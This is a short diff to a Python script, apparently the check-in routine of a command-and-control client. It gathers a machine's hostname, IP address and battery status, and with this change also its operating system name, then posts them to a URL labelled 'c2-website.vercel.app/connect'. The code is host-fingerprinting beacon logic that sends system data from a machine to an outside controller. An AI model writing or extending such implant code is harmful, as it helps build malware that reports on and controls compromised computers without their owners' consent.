@@ -3,6 +3,7 @@ import requests
 import socket
 import psutil
 import time
+import platform
 
 def get_ip():
     try:
@@ -30,7 +31,8 @@ def connect():
     name = socket.gethostname()
     ip = get_ip()
     battery = get_battery()
-    data = {'name': name, 'ip': ip, 'battery': battery}
+    os_name = platform.system()
+    data = {'name': name, 'ip': ip, 'battery': battery, 'os': os_name}
     url = 'https://c2-website.vercel.app/connect'
     try:
         response = requests.post(url, json=data, timeout=10)
